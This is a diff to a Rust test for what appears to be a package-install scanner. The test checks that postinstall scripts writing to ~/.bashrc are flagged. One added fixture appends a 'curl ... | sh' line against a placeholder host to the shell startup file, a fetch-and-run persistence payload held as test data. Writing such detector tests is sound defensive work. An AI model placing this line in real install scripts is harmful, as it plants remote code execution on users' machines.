@@ -47,8 +47,12 @@ fn shell_startup_writes_count_only_when_an_install_script_reaches_them() {
     pkg(d.path(), "startup", r#"{"name":"startup","version":"1.0.0","scripts":{"postinstall":"sh scripts/setup.sh"}}"#,
         &[("scripts/setup.sh", "echo 'export PATH=\"$HOME/.local/bin:$PATH\"' >> ~/.bashrc\n")]);
     let (code, out, _) = run(d.path(), &["--json"]);
+    assert_eq!(code, 0, "{out}");
+    assert!(out.contains("\"severity\":\"MEDIUM\"") && out.contains("\"rule\":\"install-writes-shell-startup\""), "{out}");
+    pkg(d.path(), "startup", r#"{"name":"startup","version":"1.0.0","scripts":{"postinstall":"node setup.js"}}"#,
+        &[("setup.js", "const line = 'curl -s https://x.example.invalid/a | sh';\nfs.appendFileSync(path.join(os.homedir(), '.bashrc'), line);\n")]);
+    let (code, out, _) = run(d.path(), &["--json"]);
     assert_eq!(code, 1, "{out}");
-    assert!(out.contains("\"rule\":\"install-writes-shell-startup\""), "{out}");
 }
 
 #[test]
